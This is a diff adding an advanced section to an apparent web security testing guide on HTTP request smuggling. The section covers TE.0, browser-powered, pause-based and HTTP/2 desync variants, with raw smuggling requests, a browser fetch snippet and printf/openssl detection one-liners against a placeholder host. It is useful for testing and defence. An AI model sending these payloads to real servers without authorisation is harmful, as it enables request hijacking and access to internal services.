@@ -221,7 +221,160 @@ curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-
 ```
 
 
+## Advanced Techniques (PortSwigger Research 2022-2025)
+
+### TE.0 Request Smuggling (PortSwigger Top 10 2024 #3)
+
+A variant where the front-end ignores `Transfer-Encoding` entirely (treating it as
+Content-Length: 0) while the back-end processes chunked encoding:
+
+```
+POST / HTTP/1.1
+Host: target.com
+Transfer-Encoding: chunked
+Content-Length: 0
+
+5c
+GET /admin HTTP/1.1
+Host: target.com
+Content-Length: 15
+
+x=1
+0
+
+```
+
+Affected thousands of Google Cloud-hosted websites. The front-end saw CL:0 (empty body)
+and forwarded; the back-end saw chunked and parsed the smuggled GET /admin.
+
+### Client-Side Desync (Browser-Powered Desync, James Kettle, 2022)
+
+The desync happens between the **browser** and the **front-end server**, not between
+proxy layers. The browser's connection pool gets poisoned:
+
+```javascript
+// Step 1: Trigger CL-based desync from victim's browser
+// Attacker page makes victim's browser send a request with mismatched
+// Content-Length that the server interprets differently
+
+fetch('https://target.com/api', {
+  method: 'POST',
+  body: 'x'.repeat(contentLength),  // body size doesn't match CL header
+  headers: {'Content-Length': '0'},  // browser may honor this
+  mode: 'no-cors',
+  credentials: 'include'
+});
+
+// Step 2: The leftover bytes from step 1 become the prefix of the
+// NEXT request the browser sends on the same connection
+// This next request is the victim's legitimate request → hijacked
+```
+
+### Pause-Based Desync (Apache, Varnish)
+
+Exploits timeout differences between proxy layers:
+
+```
+1. Send request headers to front-end
+2. Start sending body bytes slowly
+3. PAUSE — stop sending for N seconds
+4. Front-end times out and closes the front-end connection
+5. Back-end is still waiting for the body
+6. Send the smuggled request as the "remaining body"
+7. Back-end processes it as a new request
+```
+
+Affected Apache HTTP Server and Varnish Cache.
+
+### HTTP/2 Downgrade Smuggling (PortSwigger, 2021)
+
+When front-end speaks HTTP/2 and downgrades to HTTP/1.1 for the back-end:
+
+```
+# HTTP/2 request with crafted headers
+:method: POST
+:path: /
+:authority: target.com
+content-length: 0
+transfer-encoding: chunked
+
+# HTTP/2 allows both CL and TE simultaneously (unlike HTTP/1.1)
+# After downgrade to HTTP/1.1, back-end sees conflicting headers
+```
+
+### HTTP/2 Request Splitting via CRLF in Headers
+
+```
+# HTTP/2 header names cannot contain CRLF... but header VALUES can
+# in some implementations
+:method: GET
+:path: /
+foo: bar\r\nTransfer-Encoding: chunked
+
+# After HTTP/2 → HTTP/1.1 downgrade, the injected TE header
+# appears as a separate line, enabling CL.TE or TE.CL smuggling
+```
+
+### HTTP/2 CONNECT Abuse (PortSwigger Top 10 2025 #9)
+
+Old flaws reappearing in HTTP/2 CONNECT implementations:
+
+```
+# CONNECT method in HTTP/2 creates a tunnel
+# If the server allows CONNECT to internal ports:
+:method: CONNECT
+:authority: internal-service:8080
+
+# Can be used for internal port scanning and SSRF
+# Some implementations allow tunneling to localhost
+```
+
+### HTTP/1.1 Must Die: The Desync Endgame (Kettle, 2025)
+
+Demonstrated that every major CDN/proxy had at least one exploitable desync variant.
+Key finding: even when HTTP/1.1 smuggling is "fixed," the fix introduces new
+differential behavior that creates new smuggling vectors.
+
+### Detection Cheat Sheet
+
+```bash
+# CL.TE detection (timing-based)
+printf 'POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 4\r\n\
+Transfer-Encoding: chunked\r\n\r\n1\r\nZ\r\nQ' | \
+  timeout 10 openssl s_client -connect target.com:443 -quiet
+
+# TE.CL detection
+printf 'POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 6\r\n\
+Transfer-Encoding: chunked\r\n\r\n0\r\n\r\nX' | \
+  timeout 10 openssl s_client -connect target.com:443 -quiet
+
+# TE.0 detection (front-end ignores TE entirely)
+printf 'POST / HTTP/1.1\r\nHost: target.com\r\n\
+Transfer-Encoding: chunked\r\nContent-Length: 0\r\n\r\n\
+5c\r\nGET /404-detect HTTP/1.1\r\nHost: target.com\r\n\r\n0\r\n\r\n' | \
+  timeout 10 openssl s_client -connect target.com:443 -quiet
+
+# H2.CL detection (requires HTTP/2 client)
+# Use Burp Suite HTTP/2 or h2csmuggler
+```
+
+### Severity by Variant
+
+| Variant | Severity |
+|---|---|
+| Server-side CL.TE / TE.CL / TE.0 → request hijack | Critical |
+| Client-side desync → browser connection pool poison | High-Critical |
+| H2 downgrade → request splitting | Critical |
+| Pause-based desync (Apache/Varnish) | High |
+| HTTP/2 CONNECT → internal port scan | Medium-High |
+| Timing differential detected, no confirmed desync | Informational |
+
 ## References
 
 - OWASP Web Security Testing Guide: https://owasp.org/www-project-web-security-testing-guide/
 - PortSwigger Web Security Academy: https://portswigger.net/web-security
+- PortSwigger Research, "Browser-Powered Desync Attacks" (James Kettle, 2022)
+- PortSwigger Research, "HTTP/2: The Sequel is Always Worse" (2021)
+- PortSwigger Top 10 2024 #3: TE.0 HTTP Request Smuggling
+- PortSwigger Top 10 2025 #9: HTTP/2 CONNECT Abuse
+- Bugcrowd, "Unveiling TE.0" (Arnolfo, Gregorio, medusa)
